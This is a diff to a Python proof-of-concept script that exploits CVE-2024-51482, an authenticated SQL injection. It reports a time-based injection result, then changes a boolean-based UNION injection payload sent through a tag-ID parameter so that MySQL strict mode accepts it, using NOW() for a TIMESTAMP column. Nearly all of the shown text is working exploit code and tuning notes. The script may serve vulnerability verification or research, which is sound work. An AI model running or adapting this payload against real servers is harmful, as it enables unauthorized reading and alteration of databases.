@@ -123,11 +123,12 @@ def main() -> None:
     print(f"CVE-2024-51482 authenticated time-based SQL injection: PASS ({delay:.2f}s delta)")
 
     def boolean_status(condition: str) -> int:
-        # TagId=0 avoids rows in the real Events_Tags fixture. Both branches
-        # return HTTP 200: true yields {"result":"Ok"}, while false reaches
-        # the bound DELETE path and yields {"result":"Ok","response":0}.
+        # Events_Tags has four columns; AssignedDate (column 3) is TIMESTAMP.
+        # Use NOW() rather than a numeric literal so MySQL strict mode accepts
+        # the UNION row. Both branches return HTTP 200: true yields {"result":"Ok"},
+        # while false reaches the bound DELETE path and yields {"result":"Ok","response":0}.
         status, body = response_for_tid(
-            f"0 UNION SELECT 1,2,3,4 WHERE ({condition})"
+            f"0 UNION SELECT 1,2,NOW(),4 WHERE ({condition})"
         )
         if status != 200:
             raise SystemExit(
